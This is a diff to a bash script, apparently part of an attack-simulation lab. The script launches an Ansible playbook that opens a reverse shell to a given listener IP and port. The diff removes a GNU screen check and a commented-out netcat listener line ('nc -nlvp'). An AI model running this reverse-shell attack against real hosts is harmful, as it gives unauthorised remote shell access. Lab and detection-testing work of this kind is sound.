@@ -30,16 +30,10 @@ LISTENER_IP="$1"
 LISTENER_PORT="$2"
 CONTAINER_SSH_KEY="$VM_USER_KEY"
 
-SCREEN_BIN="$(which screen)"
-if [ -z "$SCREEN_BIN" ]; then
-   echo "Missing dependency: please install GNU screen and add it to your PATH."
-   exit 1
-fi
 
-echo -e "${BYELL}Starting listener in a detached session${RST}"
-#$SCREEN_BIN -d -m nc -nlvp "$LISTENER_PORT"
 read -n 1 -s -r -p "Please start a listener on port $LISTENER_PORT, then press any key to continue"
 
+echo ""
 echo -e "${BYELL}Running attack playbook${RST}"
 
 ansible-playbook -i ansible/hosts \
@@ -49,6 +43,3 @@ ansible-playbook -i ansible/hosts \
     --extra-vars="reverse_shell_ip=$LISTENER_IP" \
     --extra-vars="reverse_shell_port=$LISTENER_PORT" \
     ansible/run_attack_reverse_shell.yml
-
-#echo -e "${BYELL}Attaching to session in foreground${RST}"
-#$SCREEN_BIN -R
